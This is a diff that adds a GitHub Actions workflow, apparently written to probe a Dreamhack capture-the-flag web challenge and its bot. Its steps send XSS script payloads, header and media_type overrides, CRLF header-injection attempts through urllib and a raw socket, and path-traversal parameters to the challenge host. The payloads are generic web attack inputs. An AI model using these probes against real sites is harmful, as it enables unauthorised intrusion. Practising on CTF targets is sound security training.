@@ -1,0 +1,99 @@
+name: ctf-recon
+on:
+  workflow_dispatch: {}
+
+jobs:
+  recon:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Basic connectivity
+        run: |
+          set -x
+          echo "== web (13720) root =="
+          curl -sv --max-time 10 'http://host3.dreamhack.games:13720/' 2>&1 || true
+          echo
+          echo "== bot (19607) root =="
+          curl -sv --max-time 10 'http://host3.dreamhack.games:19607/' 2>&1 || true
+          echo
+          echo "== bot app-url =="
+          curl -sv --max-time 10 'http://host3.dreamhack.games:19607/app-url' 2>&1 || true
+
+      - name: Escaping test
+        run: |
+          set -x
+          curl -sv --max-time 10 -G 'http://host3.dreamhack.games:13720/' \
+            --data-urlencode 'data={"context":{"user":"<script>alert(1)</script>"}}' 2>&1 || true
+
+      - name: Headers / media_type override test
+        run: |
+          set -x
+          curl -sv --max-time 10 -G 'http://host3.dreamhack.games:13720/' \
+            --data-urlencode 'data={"context":{"user":"Guest"},"media_type":"text/plain"}' 2>&1 || true
+
+      - name: CRLF in header value test
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import urllib.request, json
+          data = json.dumps({"context":{"user":"Guest"},"headers":{"X-Test":"a\r\n\r\n<script>alert(1)</script>"}})
+          import urllib.parse
+          url = "http://host3.dreamhack.games:13720/?" + urllib.parse.urlencode({"data": data})
+          req = urllib.request.Request(url)
+          try:
+              resp = urllib.request.urlopen(req, timeout=10)
+              print("STATUS", resp.status)
+              print(resp.read())
+              print(dict(resp.getheaders()))
+          except Exception as e:
+              print("ERROR", repr(e))
+              body = getattr(e, "read", None)
+              if body:
+                  print(e.read())
+          EOF
+
+      - name: Raw socket CRLF probe (bypass client-side validation)
+        run: |
+          set -x
+          python3 - <<'EOF'
+          import socket, urllib.parse, json
+
+          host = "host3.dreamhack.games"
+          port = 13720
+
+          data = json.dumps({"context": {"user": "Guest"}})
+          qs = urllib.parse.urlencode({"data": data})
+
+          req = (
+              f"GET /?{qs} HTTP/1.1\r\n"
+              f"Host: {host}\r\n"
+              "User-Agent: recon\r\n"
+              "Connection: close\r\n"
+              "\r\n"
+          ).encode()
+
+          s = socket.create_connection((host, port), timeout=10)
+          s.sendall(req)
+          buf = b""
+          try:
+              while True:
+                  chunk = s.recv(4096)
+                  if not chunk:
+                      break
+                  buf += chunk
+          except Exception as e:
+              print("recv error", e)
+          print(buf.decode(errors="replace"))
+          EOF
+
+      - name: Name/path-traversal + misc param tests
+        run: |
+          set -x
+          for payload in \
+            '{"context":{"user":"Guest"},"name":"../index.html"}' \
+            '{"context":{"user":"Guest"},"status_code":"200\r\nX-Foo: bar"}' \
+            '{"name":"index.html"}' \
+            'not-json' ; do
+            echo "---- payload: $payload ----"
+            curl -s -i --max-time 10 -G 'http://host3.dreamhack.games:13720/' --data-urlencode "data=$payload" || true
+            echo
+          done
